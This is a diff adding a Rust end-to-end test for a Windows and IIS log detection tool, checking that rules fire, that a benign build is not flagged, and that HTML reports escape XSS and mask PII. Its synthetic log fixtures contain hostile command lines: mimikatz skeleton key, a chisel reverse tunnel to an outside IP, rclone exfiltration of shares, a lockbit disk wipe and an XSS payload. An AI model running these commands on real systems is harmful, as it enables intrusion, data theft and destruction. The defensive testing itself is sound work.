@@ -1493,6 +1493,128 @@ fn cli_ui_disclaimer_alignment_and_zero_rust_jargon() -> Result<(), String> {
     Ok(())
 }
 
+#[test]
+fn ontology_inference_win110_coverage_and_editorial_html_report_end_to_end() -> Result<(), String> {
+    use fdai_contracts::xlsx_workbook::WorkbookLocale;
+    use fdai_log_win::html_report::{render_onprem_html_report, HtmlReportOptions};
+    use fdai_log_win::model::MaskScope;
+
+    let dir = make_temp_dir("ontology_html_win110")?;
+
+    // 1. Synthetic multi-pattern Windows + IIS + DB log covering extended 110 patterns + XSS payload + benign VS msbuild
+    let win_xml = r#"<Events>
+<Event><System><Provider Name="Microsoft-Windows-Security-Auditing"/><EventID>4688</EventID><TimeCreated SystemTime="2026-12-16T01:00:00Z"/><Computer>APP-SRV-01</Computer></System><EventData><Data Name="SubjectUserName">svc_web</Data><Data Name="NewProcessName">C:\Temp\GodPotato-NET4.exe</Data><Data Name="CommandLine">GodPotato-NET4.exe -cmd "cmd /c whoami"</Data></EventData></Event>
+<Event><System><Provider Name="Microsoft-Windows-Security-Auditing"/><EventID>4688</EventID><TimeCreated SystemTime="2026-12-16T01:01:00Z"/><Computer>APP-SRV-01</Computer></System><EventData><Data Name="SubjectUserName">svc_web</Data><Data Name="NewProcessName">C:\Windows\System32\cmstp.exe</Data><Data Name="CommandLine">cmstp.exe /ni /s C:\Users\Public\bypass.inf</Data></EventData></Event>
+<Event><System><Provider Name="Microsoft-Windows-Security-Auditing"/><EventID>4688</EventID><TimeCreated SystemTime="2026-12-16T01:02:00Z"/><Computer>APP-SRV-01</Computer></System><EventData><Data Name="SubjectUserName">svc_web</Data><Data Name="NewProcessName">C:\Windows\System32\appcmd.exe</Data><Data Name="CommandLine">appcmd.exe install module /name:EvilMod /image:C:\Users\Public\evil.dll</Data></EventData></Event>
+<Event><System><Provider Name="Microsoft-Windows-Security-Auditing"/><EventID>7045</EventID><TimeCreated SystemTime="2026-12-16T01:03:00Z"/><Computer>APP-SRV-01</Computer></System><EventData><Data Name="SubjectUserName">svc_web</Data><Data Name="ImagePath">C:\Temp\RTCore64.sys</Data></EventData></Event>
+<Event><System><Provider Name="Microsoft-Windows-Security-Auditing"/><EventID>4688</EventID><TimeCreated SystemTime="2026-12-16T01:04:00Z"/><Computer>DC01</Computer></System><EventData><Data Name="SubjectUserName">svc_web</Data><Data Name="NewProcessName">C:\Temp\m.exe</Data><Data Name="CommandLine">mimikatz.exe "privilege::debug" "misc::skeleton"</Data></EventData></Event>
+<Event><System><Provider Name="Microsoft-Windows-Security-Auditing"/><EventID>4688</EventID><TimeCreated SystemTime="2026-12-16T01:05:00Z"/><Computer>APP-SRV-01</Computer></System><EventData><Data Name="SubjectUserName">svc_web</Data><Data Name="NewProcessName">C:\Temp\chisel.exe</Data><Data Name="CommandLine">chisel.exe client 203.0.113.88:443 R:3389:127.0.0.1:3389</Data></EventData></Event>
+<Event><System><Provider Name="Microsoft-Windows-Security-Auditing"/><EventID>4688</EventID><TimeCreated SystemTime="2026-12-16T01:06:00Z"/><Computer>APP-SRV-01</Computer></System><EventData><Data Name="SubjectUserName">svc_web</Data><Data Name="NewProcessName">C:\Temp\r.exe</Data><Data Name="CommandLine">rclone.exe copy C:\Shares mega:exfil</Data></EventData></Event>
+<Event><System><Provider Name="Microsoft-Windows-Security-Auditing"/><EventID>4688</EventID><TimeCreated SystemTime="2026-12-16T01:07:00Z"/><Computer>APP-SRV-01</Computer></System><EventData><Data Name="SubjectUserName">svc_web</Data><Data Name="NewProcessName">C:\Temp\d.exe</Data><Data Name="CommandLine">responder.py -I eth0 &amp;&amp; mitm6 -d corp.local</Data></EventData></Event>
+<Event><System><Provider Name="Microsoft-Windows-Security-Auditing"/><EventID>4688</EventID><TimeCreated SystemTime="2026-12-16T01:08:00Z"/><Computer>APP-SRV-01</Computer></System><EventData><Data Name="SubjectUserName">svc_web</Data><Data Name="NewProcessName">C:\Temp\w.exe</Data><Data Name="CommandLine">lockbit.exe \\.\PhysicalDrive0</Data></EventData></Event>
+<Event><System><Provider Name="Microsoft-Windows-Security-Auditing"/><EventID>4688</EventID><TimeCreated SystemTime="2026-12-16T01:09:00Z"/><Computer>SQL-01</Computer></System><EventData><Data Name="SubjectUserName">sa</Data><Data Name="NewProcessName">sqlcmd.exe</Data><Data Name="CommandLine">CREATE ASSEMBLY EvilClr FROM 0x4D5A WITH PERMISSION_SET = UNSAFE</Data></EventData></Event>
+<Event><System><Provider Name="Microsoft-Windows-Security-Auditing"/><EventID>4688</EventID><TimeCreated SystemTime="2026-12-16T01:10:00Z"/><Computer>BUILD-01</Computer></System><EventData><Data Name="SubjectUserName">buildbot</Data><Data Name="NewProcessName">C:\Program Files\Microsoft Visual Studio\2022\MSBuild\Current\Bin\MSBuild.exe</Data><Data Name="CommandLine">"C:\Program Files\Microsoft Visual Studio\2022\MSBuild\Current\Bin\MSBuild.exe" App.sln</Data></EventData></Event>
+</Events>"#;
+    let iis_log = "\
+#Software: Microsoft Internet Information Services 10.0\n\
+#Fields: date time s-ip cs-method cs-uri-stem cs-uri-query c-ip cs(User-Agent) sc-status time-taken\n\
+2026-12-16 00:59:00 10.0.0.5 POST /_layouts/15/ToolPane.aspx DisplayMode=Edit&x=<script>alert(1)</script> 203.0.113.88 Mozilla/5.0 200 35\n";
+
+    let win_path = dir.join("win110.xml");
+    let iis_path = dir.join("u_ex_sp.log");
+    fs::write(&win_path, win_xml).map_err(|e| e.to_string())?;
+    fs::write(&iis_path, iis_log).map_err(|e| e.to_string())?;
+
+    let report = run_onprem_analysis(&AnalyzeOptions {
+        inputs: vec![win_path.clone(), iis_path.clone()],
+        quiet: true,
+        ..AnalyzeOptions::default()
+    })?;
+
+    for expected_rule in [
+        "WEB-SHAREPOINT-EXPLOIT-001",
+        "DB-MSSQL-CLR-AGENT-002",
+        "WEB-IIS-MODULE-BACKDOOR-001",
+        "WIN-LOLBIN-EXTENDED-001",
+        "WIN-POTATO-PRIVESC-001",
+        "WIN-BYOVD-PPL-BYPASS-001",
+        "AD-SILVER-SKELETON-001",
+        "NET-POISON-RESPONDER-MITM6-001",
+        "NET-TUNNEL-EXFIL-EXT-001",
+        "WIN-RANSOM-WIPER-MBR-001",
+    ] {
+        assert!(
+            report.rule_summaries.iter().any(|r| r.rule_id == expected_rule),
+            "expected win110 rule `{expected_rule}` to fire; got: {:?}",
+            report.rule_summaries.iter().map(|r| &r.rule_id).collect::<Vec<_>>()
+        );
+    }
+    // Benign Visual Studio build on BUILD-01 must NOT trigger WIN-LOLBIN-EXTENDED-001
+    assert!(
+        !report
+            .findings
+            .iter()
+            .any(|f| f.host == "BUILD-01" && f.rule_id == "WIN-LOLBIN-EXTENDED-001"),
+        "benign Visual Studio MSBuild must NOT false-positive"
+    );
+
+    // Verify Ontology Inference produced confirmed episodes, cross-layer inferences, graph, and P0 playbook
+    let onto = &report.ontology_inference;
+    assert!(onto.overall_risk_score >= 80, "risk score should be critical: {}", onto.overall_risk_score);
+    assert!(onto.confirmed_intrusion_episodes >= 1);
+    assert!(!onto.nodes.is_empty() && !onto.edges.is_empty());
+    assert!(onto.priority_remediations.iter().any(|p| p.priority == "P0"));
+
+    // Verify standalone editorial HTML report: SVG diagrams, priority playbook, disclaimer, XSS safety, and PII masking
+    let html_raw = render_onprem_html_report(
+        &report,
+        &HtmlReportOptions {
+            locale: WorkbookLocale::Ko,
+            mask_scope: MaskScope::None,
+            scope_label: None,
+        },
+    );
+    assert!(html_raw.contains("Content-Security-Policy"));
+    assert!(html_raw.contains("<svg viewBox=\"0 0 200 124\""));
+    assert!(html_raw.contains("Ontology Attack Graph"));
+    assert!(html_raw.contains("Kill-Chain Stage Heatmap"));
+    assert!(html_raw.contains("참고용 안내"));
+    assert!(html_raw.contains("STEP 01"));
+    assert!(
+        !html_raw.contains("<script>alert(1)</script>"),
+        "attacker XSS payload in log must be strictly escaped in HTML report"
+    );
+
+    let html_masked = render_onprem_html_report(
+        &report,
+        &HtmlReportOptions {
+            locale: WorkbookLocale::Ko,
+            mask_scope: MaskScope::All,
+            scope_label: None,
+        },
+    );
+    assert!(!html_masked.contains("203.0.113.88"), "masked HTML must redact raw public IP");
+    assert!(!html_masked.contains("svc_web"), "masked HTML must redact raw account");
+
+    // Verify CLI `--report-xlsx` automatically creates sibling editorial `.html` report too
+    let out_xlsx = dir.join("bundle.xlsx");
+    run_cli(&[
+        String::from("analyze"),
+        win_path.display().to_string(),
+        iis_path.display().to_string(),
+        String::from("--report-xlsx"),
+        out_xlsx.display().to_string(),
+        String::from("--non-interactive"),
+        String::from("--no-mask-pii"),
+        String::from("--quiet"),
+    ])?;
+    assert!(out_xlsx.exists(), "Excel report must be created");
+    assert!(out_xlsx.with_extension("html").exists(), "sibling editorial HTML report must be auto-created alongside Excel");
+
+    let _ = fs::remove_dir_all(&dir);
+    Ok(())
+}
+
 fn simple_b64_encode(bytes: &[u8]) -> String {
     const TABLE: &[u8; 64] = b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
     let mut out = String::new();
